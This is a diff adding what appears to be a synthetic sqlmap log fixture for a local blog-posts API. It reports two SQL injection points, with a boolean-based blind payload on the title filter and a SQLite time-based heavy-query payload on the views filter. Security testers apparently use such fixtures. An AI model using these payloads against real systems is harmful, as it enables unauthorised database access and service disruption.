@@ -1,0 +1,30 @@
+sqlmap/1.10.12#stable (http://sqlmap.org)
+
+[*] starting at 10:00:00
+
+[10:00:01] [INFO] resuming back-end DBMS 'sqlite'
+[10:00:01] [INFO] fetched random HTTP User-Agent header value 'Mozilla/5.0 (synthetic-fixture)'
+[10:00:01] [INFO] tested connections
+[10:00:01] [INFO] target URL: http://127.0.0.1:8057/items/blog_posts?filter%5Btitle%5D%5B_eq%5D=parity%20alpha
+
+custom injection marker ('*') found in option '-u'. Do you want to process it? [Y/n] N
+[10:00:02] [INFO] testing connection to the target URL
+got a 200 response (synthetic fixture)
+
+sqlmap identified the following injection point(s) with a total of 42 HTTP(s) requests:
+---
+Parameter: title (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause (synthetic fixture)
+    Payload: filter[title][_eq]=parity alpha' AND 1=1 AND 'x'='x
+---
+
+[10:00:20] [INFO] testing target(s) against other endpoints (synthetic block, second param)
+---
+Parameter: views (GET)
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query) (synthetic fixture)
+    Payload: filter[views][_eq]=1' AND 3594=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'x'='x
+---
+
+[*] shutting down at 10:04:41
